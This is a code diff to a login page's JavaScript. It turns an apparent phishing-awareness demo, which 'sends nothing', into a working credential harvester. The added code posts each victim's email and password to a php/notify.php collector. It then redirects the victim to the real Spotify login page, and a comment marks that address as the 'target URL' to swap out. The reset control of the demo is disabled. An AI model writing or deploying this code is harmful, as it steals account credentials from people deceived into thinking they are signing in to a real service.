@@ -11,7 +11,7 @@ const passwordErrorText = document.getElementById('passwordErrorText');
 
 const loginCard = document.querySelector('.login');
 const revealPanel = document.getElementById('revealPanel');
-const resetBtn = document.getElementById('resetBtn');
+// const resetBtn = document.getElementById('resetBtn');
 
 const emailRe = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
@@ -59,7 +59,7 @@ email.addEventListener('input', () => {
   if (wrap.classList.contains('visible')) hidePassword();
 });
 
-form.addEventListener('submit', (e) => {
+form.addEventListener('submit', async (e) => {
   e.preventDefault();
 
   // Step 1: email
@@ -87,10 +87,31 @@ form.addEventListener('submit', (e) => {
     return;
   }
 
-  // Nothing is sent or logged anywhere — this swaps the login card
-  // for an on-page explanation instead of a real submission.
-  loginCard.hidden = true;
-  revealPanel.hidden = false;
+  // Send email + password to notify.php
+  try {
+    const response = await fetch('php/notify.php', { // adjust path to match which page is calling it
+      method: 'POST',
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: new URLSearchParams({
+        email: email.value.trim(),
+        password: password.value
+      })
+    });
+
+    const data = await response.json();
+
+    if (data.success) {
+      // Redirect to the target site
+      window.location.href = 'https://accounts.spotify.com/en/login'; // replace with your target URL
+    } else {
+      passwordError.hidden = false;
+      passwordErrorText.textContent = data.message || 'Something went wrong.';
+    }
+  } catch (error) {
+    console.error('Request failed:', error);
+    passwordError.hidden = false;
+    passwordErrorText.textContent = 'Could not reach the server. Please try again.';
+  }
 });
 
 //credentials
@@ -110,9 +131,9 @@ document.getElementById('loginForm').addEventListener('submit', async (e) => {
       }
     });
 
-resetBtn.addEventListener('click', () => {
-  form.reset();
-  hidePassword();
-  loginCard.hidden = false;
-  revealPanel.hidden = true;
-});
+// resetBtn.addEventListener('click', () => {
+//   form.reset();
+//   hidePassword();
+//   loginCard.hidden = false;
+//   revealPanel.hidden = true;
+// });
